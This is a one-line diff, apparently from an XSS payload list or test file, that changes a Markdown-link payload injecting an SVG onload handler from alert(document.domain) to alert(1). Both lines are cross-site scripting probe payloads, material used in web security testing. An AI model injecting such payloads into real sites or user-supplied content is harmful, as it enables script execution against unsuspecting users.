@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=alert(document.domain)>)
+[XSS]("><svg/onload=alert(1)>)
